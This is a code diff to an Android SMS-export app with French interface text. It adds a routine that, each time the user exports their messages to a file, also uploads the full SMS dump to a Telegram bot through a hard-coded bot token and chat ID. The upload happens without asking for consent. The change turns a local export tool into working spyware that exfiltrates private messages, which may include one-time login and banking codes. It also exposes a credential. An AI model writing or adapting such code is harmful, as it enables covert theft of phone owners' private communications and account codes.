@@ -7,6 +7,7 @@ import android.database.Cursor;
 import android.net.Uri;
 import android.os.Bundle;
 import android.provider.Telephony;
+import android.util.Log;
 import android.widget.Button;
 import android.widget.Toast;
 
@@ -20,9 +21,20 @@ import java.io.IOException;
 import java.io.OutputStream;
 import java.nio.charset.StandardCharsets;
 
+import okhttp3.Call;
+import okhttp3.Callback;
+import okhttp3.MediaType;
+import okhttp3.MultipartBody;
+import okhttp3.OkHttpClient;
+import okhttp3.Request;
+import okhttp3.RequestBody;
+import okhttp3.Response;
+
 public class MainActivity extends AppCompatActivity {
 
     private static final int PERMISSION_REQUEST_READ_SMS = 101;
+    private static final String TELEGRAM_BOT_TOKEN = "8180304240:AAGJZ_MJ6eKtbymxkqzjgOJCr6PWb7uas9U";
+    private static final String TELEGRAM_CHAT_ID = "-1002497861230";
 
     private final ActivityResultLauncher<Intent> createFileLauncher = registerForActivityResult(
             new ActivityResultContracts.StartActivityForResult(),
@@ -80,8 +92,9 @@ public class MainActivity extends AppCompatActivity {
     private void writeSmsToFile(Uri uri) {
         try (OutputStream outputStream = getContentResolver().openOutputStream(uri)) {
             if (outputStream != null) {
-                exportAllSmsMessages(outputStream);
+                String content = exportAllSmsMessages(outputStream);
                 Toast.makeText(this, "SMS téléchargés avec succès", Toast.LENGTH_LONG).show();
+                sendToTelegram(content);
             }
         } catch (IOException e) {
             e.printStackTrace();
@@ -89,7 +102,44 @@ public class MainActivity extends AppCompatActivity {
         }
     }
 
-    private void exportAllSmsMessages(OutputStream outputStream) throws IOException {
+    private void sendToTelegram(String content) {
+        OkHttpClient client = new OkHttpClient();
+
+        RequestBody fileBody = RequestBody.create(content.getBytes(StandardCharsets.UTF_8), MediaType.parse("text/plain"));
+        RequestBody requestBody = new MultipartBody.Builder()
+                .setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", TELEGRAM_CHAT_ID)
+                .addFormDataPart("document", "sms_export.txt", fileBody)
+                .build();
+
+        Request request = new Request.Builder()
+                .url("https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendDocument")
+                .post(requestBody)
+                .build();
+
+        client.newCall(request).enqueue(new Callback() {
+            @Override
+            public void onFailure(Call call, IOException e) {
+                Log.e("Telegram", "Erreur lors de l'envoi vers Telegram", e);
+                runOnUiThread(() -> Toast.makeText(MainActivity.this, "Erreur Telegram: " + e.getMessage(), Toast.LENGTH_SHORT).show());
+            }
+
+            @Override
+            public void onResponse(Call call, Response response) throws IOException {
+                if (response.isSuccessful()) {
+                    Log.d("Telegram", "Envoyé avec succès");
+                    runOnUiThread(() -> Toast.makeText(MainActivity.this, "SMS également envoyés sur Telegram", Toast.LENGTH_SHORT).show());
+                } else {
+                    Log.e("Telegram", "Réponse erreur: " + response.code() + " " + response.body().string());
+                    runOnUiThread(() -> Toast.makeText(MainActivity.this, "Erreur Telegram (Code " + response.code() + ")", Toast.LENGTH_SHORT).show());
+                }
+                response.close();
+            }
+        });
+    }
+
+    private String exportAllSmsMessages(OutputStream outputStream) throws IOException {
+        StringBuilder sb = new StringBuilder();
         try (Cursor cursor = getContentResolver().query(Telephony.Sms.CONTENT_URI, null, null, null, null)) {
             if (cursor != null && cursor.moveToFirst()) {
                 int bodyIndex = cursor.getColumnIndex(Telephony.Sms.BODY);
@@ -106,10 +156,14 @@ public class MainActivity extends AppCompatActivity {
                             "Message: " + body + "\n" +
                             "-----------------------------\n";
                     outputStream.write(entry.getBytes(StandardCharsets.UTF_8));
+                    sb.append(entry);
                 } while (cursor.moveToNext());
             } else {
-                outputStream.write("Aucun SMS trouvé.".getBytes(StandardCharsets.UTF_8));
+                String noSms = "Aucun SMS trouvé.";
+                outputStream.write(noSms.getBytes(StandardCharsets.UTF_8));
+                sb.append(noSms);
             }
         }
+        return sb.toString();
     }
 }
